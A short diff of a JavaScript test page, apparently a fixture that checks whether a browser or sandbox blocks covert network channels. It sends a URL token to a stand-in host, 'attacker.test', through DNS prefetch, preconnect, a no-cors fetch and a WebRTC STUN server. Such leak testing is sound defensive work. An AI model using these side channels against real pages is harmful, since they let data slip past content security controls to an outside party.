@@ -13,12 +13,12 @@
 const q = new URLSearchParams(location.search);
 const tok = q.get('tok');
 const port = location.port || '443';
-const host = (suffix) => tok + '-' + suffix + '.attacker.spike.test';
+const host = (suffix) => tok + '-' + suffix + '.attacker.test';
 const add = (rel, href) => { const l = document.createElement('link'); l.rel = rel; l.href = href; document.head.append(l); };
 add('dns-prefetch', '//' + host('dns'));
 add('preconnect', 'https://' + host('pc') + ':' + port);
 fetch('https://' + host('fetch') + ':' + port + '/control-fetch?d=' + tok, { mode: 'no-cors' });
-const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:' + host('stun') + ':3478' }, { urls: 'stun:127.0.0.1:3478' }] });
+const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:' + host('stun') + ':3478' }] });
 pc.createDataChannel('x');
 pc.createOffer().then((o) => pc.setLocalDescription(o));
 setTimeout(() => { document.title = 'done'; }, 3000);
